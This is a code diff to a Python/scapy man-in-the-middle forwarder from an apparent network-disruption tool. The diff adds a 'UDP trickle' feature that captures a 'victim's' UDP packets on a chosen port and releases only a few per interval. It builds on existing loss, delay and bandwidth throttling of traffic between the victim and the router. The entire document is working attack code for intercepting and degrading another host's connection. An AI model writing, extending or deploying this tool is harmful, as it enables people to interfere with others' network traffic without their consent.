@@ -2,6 +2,7 @@ import heapq
 import random
 import threading
 import time
+from collections import deque
 
 from scapy.all import IP, Ether, AsyncSniffer, conf
 
@@ -14,6 +15,8 @@ _MAX_DELAY_MS = 5000
 _MAX_DELAY_QUEUE_PACKETS = 2000
 # Upper bound for token-bucket rate (kbps); 10e6 kbps ≈ 10 Gbps.
 _MAX_SHAPING_KBPS = 10_000_000.0
+# After a stall, release at most this many intervals so the queue does not dump.
+_TRICKLE_MAX_SLOTS = 50
 
 
 def _mac_key(value) -> str:
@@ -67,6 +70,19 @@ class MitmForwarder:
         self._bucket_tokens_out = 0.0
         self._bucket_last_in = None
         self._bucket_tokens_in = 0.0
+        # One UDP port, one queue. 0 holds nothing. No pass-through cap.
+        self.udp_trickle_enabled = False
+        self.udp_trickle_port = 0
+        self.udp_trickle_inbound = True
+        self.udp_trickle_outbound = True
+        self.udp_trickle_packets = 1
+        self.udp_trickle_interval_ms = 100
+        self._trickle_q: deque[bytes] = deque()
+        self._trickle_lock = threading.Lock()
+        self._trickle_last_ms = 0
+        self._trickle_thread = None
+        self._trickle_event = threading.Event()
+        self._trickle_thread_disabled = False
 
     def start(
         self,
@@ -215,6 +231,7 @@ class MitmForwarder:
                 target=safe_daemon_target(self._delay_worker), daemon=True
             )
             self._delay_thread.start()
+        self._ensure_trickle_thread()
 
     def pass_all_live(self) -> None:
         """Resume full forwarding without stopping the sniffer (instant Percent Cut OFF)."""
@@ -237,6 +254,11 @@ class MitmForwarder:
     def stop(self):
         self.running = False
         self._delay_event.set()
+        try:
+            self._trickle_event.set()
+        except Exception:
+            pass
+        self._flush_udp_trickle()
         with self._delay_lock:
             self._delay_heap.clear()
         sniffer = self.sniffer
@@ -290,7 +312,177 @@ class MitmForwarder:
             'loss_pct_to_victim': self.loss_pct_to_victim,
             'max_kbps_from_victim': self.max_kbps_from_victim,
             'max_kbps_to_victim': self.max_kbps_to_victim,
+            'udp_trickle_queued': self.udp_trickle_queued(),
         }
+
+    def configure_udp_trickle(
+        self,
+        *,
+        port: int,
+        inbound: bool,
+        outbound: bool,
+        packets: int,
+        interval_ms: int,
+    ) -> None:
+        """Hold one UDP port and release ``packets`` of them every ``interval_ms``."""
+        try:
+            port = int(port)
+        except (TypeError, ValueError):
+            port = 0
+        try:
+            packets = int(packets)
+        except (TypeError, ValueError):
+            packets = 1
+        try:
+            interval_ms = int(interval_ms)
+        except (TypeError, ValueError):
+            interval_ms = 100
+        port = max(0, min(65535, port))
+        packets = max(0, min(9999, packets))
+        interval_ms = max(1, min(60000, interval_ms))
+        inbound = bool(inbound)
+        outbound = bool(outbound)
+        enabled = port >= 1 and (inbound or outbound)
+        flush: list[bytes] = []
+        with self._trickle_lock:
+            was = bool(self.udp_trickle_enabled)
+            port_changed = int(self.udp_trickle_port or 0) != port
+            self.udp_trickle_port = port
+            self.udp_trickle_inbound = inbound
+            self.udp_trickle_outbound = outbound
+            self.udp_trickle_packets = packets
+            self.udp_trickle_interval_ms = interval_ms
+            self.udp_trickle_enabled = enabled
+            if self._trickle_q and (port_changed or not enabled):
+                flush = list(self._trickle_q)
+                self._trickle_q.clear()
+            if not enabled or (enabled and not was):
+                self._trickle_last_ms = 0
+        for raw in flush:
+            self._send_raw(raw)
+            self._fwd_count += 1
+        if enabled:
+            self._ensure_trickle_thread()
+
+    def clear_udp_trickle(self, *, flush: bool = True) -> None:
+        if flush:
+            self._flush_udp_trickle()
+            return
+        with self._trickle_lock:
+            self.udp_trickle_enabled = False
+            self._trickle_last_ms = 0
+            self._trickle_q.clear()
+
+    def udp_trickle_queued(self) -> int:
+        with self._trickle_lock:
+            return len(self._trickle_q)
+
+    def offer_udp_trickle(self, direction: str, sport: int, dport: int, raw: bytes) -> bool:
+        """Hold ``raw`` when it is the configured UDP port in that direction."""
+        with self._trickle_lock:
+            if not self._trickle_matches_locked(direction, sport, dport):
+                return False
+            self._trickle_q.append(raw)
+            return True
+
+    def _trickle_matches_locked(self, direction: str, sport: int, dport: int) -> bool:
+        if not self.udp_trickle_enabled:
+            return False
+        port = int(self.udp_trickle_port or 0)
+        if port < 1 or port > 65535:
+            return False
+        if direction == 'out' and not self.udp_trickle_outbound:
+            return False
+        if direction == 'in' and not self.udp_trickle_inbound:
+            return False
+        if direction not in ('in', 'out'):
+            return False
+        try:
+            sport = int(sport)
+            dport = int(dport)
+        except (TypeError, ValueError):
+            return False
+        return sport == port or dport == port
+
+    def _trickle_take_due(self, now_ms: int) -> list[bytes]:
+        """Release the packets whose interval has elapsed. First call only starts the clock."""
+        with self._trickle_lock:
+            if not self.udp_trickle_enabled:
+                return []
+            now_ms = int(now_ms)
+            if self._trickle_last_ms <= 0:
+                self._trickle_last_ms = now_ms
+                return []
+            interval = max(1, int(self.udp_trickle_interval_ms or 1))
+            burst = max(0, int(self.udp_trickle_packets or 0))
+            elapsed = now_ms - int(self._trickle_last_ms)
+            if elapsed < interval:
+                return []
+            slots = int(elapsed // interval)
+            if slots > _TRICKLE_MAX_SLOTS:
+                slots = _TRICKLE_MAX_SLOTS
+                self._trickle_last_ms = now_ms
+            else:
+                self._trickle_last_ms += slots * interval
+            allow = slots * burst
+            out: list[bytes] = []
+            while allow > 0 and self._trickle_q:
+                out.append(self._trickle_q.popleft())
+                allow -= 1
+            return out
+
+    def _maybe_hold_udp(self, pkt, direction: str) -> bool:
+        if not self.udp_trickle_enabled:
+            return False
+        try:
+            if not pkt.haslayer('UDP'):
+                return False
+            udp = pkt['UDP']
+            sport = int(udp.sport)
+            dport = int(udp.dport)
+            raw = bytes(pkt)
+        except Exception:
+            return False
+        return self.offer_udp_trickle(direction, sport, dport, raw)
+
+    def _flush_udp_trickle(self) -> None:
+        with self._trickle_lock:
+            self.udp_trickle_enabled = False
+            self._trickle_last_ms = 0
+            pending = list(self._trickle_q)
+            self._trickle_q.clear()
+        for raw in pending:
+            self._send_raw(raw)
+            self._fwd_count += 1
+
+    def _ensure_trickle_thread(self) -> None:
+        if (
+            not self.udp_trickle_enabled
+            or getattr(self, '_trickle_thread_disabled', False)
+            or not self.running
+        ):
+            return
+        thr = getattr(self, '_trickle_thread', None)
+        if thr is not None and thr.is_alive():
+            self._trickle_event.set()
+            return
+        self._trickle_thread = threading.Thread(
+            target=safe_daemon_target(self._trickle_worker),
+            name='zubcut-udp-trickle',
+            daemon=True,
+        )
+        self._trickle_thread.start()
+
+    def _trickle_worker(self) -> None:
+        while self.running:
+            batch = self._trickle_take_due(int(time.monotonic() * 1000))
+            for raw in batch:
+                self._send_raw(raw)
+                self._fwd_count += 1
+            if not self.running:
+                break
+            self._trickle_event.wait(0.02)
+            self._trickle_event.clear()
 
     def _delay_worker(self):
         while self.running:
@@ -465,6 +657,8 @@ class MitmForwarder:
             pkt[Ether].src = self.my_mac
             pkt[Ether].dst = self.router['mac']
             self._fix_checksums(pkt)
+            if self._maybe_hold_udp(pkt, 'out'):
+                return
             dms = self._queued_delay_ms(self.delay_ms_from_victim, self.jitter_ms_from_victim)
             if dms > 0:
                 raw = bytes(pkt)
@@ -495,6 +689,8 @@ class MitmForwarder:
             pkt[Ether].src = self.my_mac
             pkt[Ether].dst = self.victim['mac']
             self._fix_checksums(pkt)
+            if self._maybe_hold_udp(pkt, 'in'):
+                return
             dms = self._queued_delay_ms(self.delay_ms_to_victim, self.jitter_ms_to_victim)
             if dms > 0:
                 raw = bytes(pkt)
